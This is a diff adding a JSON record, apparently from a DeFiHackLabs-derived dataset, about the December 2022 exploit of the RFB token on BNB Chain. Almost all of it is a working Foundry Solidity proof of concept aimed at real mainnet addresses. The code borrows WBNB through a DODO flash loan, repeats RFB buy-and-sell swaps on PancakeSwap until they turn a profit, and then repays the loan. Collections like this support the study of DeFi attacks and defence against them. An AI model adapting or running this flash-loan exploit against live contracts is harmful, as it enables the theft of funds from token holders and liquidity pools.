@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20221201_rfb",
+  "slug": "rfb_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "RFB",
+  "attack_date": "2022-12-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "RFB - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BlockSecTeam/status/1599991294947778560\n// @TX\n// https://bscscan.com/tx/0xcc8fdb3c6af8bb9dfd87e913b743a13bbf138a143c27e0f387037887d28e3c7a\n\ncontract ContractTest is Test {\n    IERC20 RFB = IERC20(0x26f1457f067bF26881F311833391b52cA871a4b5);\n    IWBNB WBNB = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x03184AAA6Ad4F7BE876423D9967d1467220a544e);\n    address dodo = 0x0fe261aeE0d1C4DFdDee4102E82Dd425999065F4;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 23_649_423);\n    }\n\n    function testExploit() public payable {\n        RFB.approve(address(Router), type(uint256).max);\n        WBNB.approve(address(Router), type(uint256).max);\n        payable(address(uint160(0))).transfer(address(this).balance);\n        DVM(dodo).flashLoan(20 * 1e18, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        WBNB.withdraw(20 * 1e18);\n        for (uint256 i = 0; i < 50; i++) {\n            try this.check(20 * 1e18 - i) {}\n            catch {\n                continue;\n            }\n        }\n        WBNB.deposit{value: address(this).balance}();\n        WBNB.transfer(dodo, 20 * 1e18);\n    }\n\n    function check(\n        uint256 amount\n    ) public payable {\n        uint256 BNBBalance = address(this).balance;\n        BNBToRFB(amount);\n        RFBToBNB();\n        require(address(this).balance - BNBBalance > 0);\n    }\n\n    function BNBToRFB(\n        uint256 amount\n    ) public payable {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(RFB);\n        Router.swapExactETHForTokensSupportingFeeOnTransferTokens{value: amount}(\n            0, path, address(this), block.timestamp\n        );\n    }\n\n    function RFBToBNB() public payable {\n        address[] memory path = new address[](2);\n        path[0] = address(RFB);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForETHSupportingFeeOnTransferTokens(\n            RFB.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-12/RFB_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://bscscan.com/tx/0xcc8fdb3c6af8bb9dfd87e913b743a13bbf138a143c27e0f387037887d28e3c7a",
+      "https://twitter.com/BlockSecTeam/status/1599991294947778560"
+    ]
+  }
+}
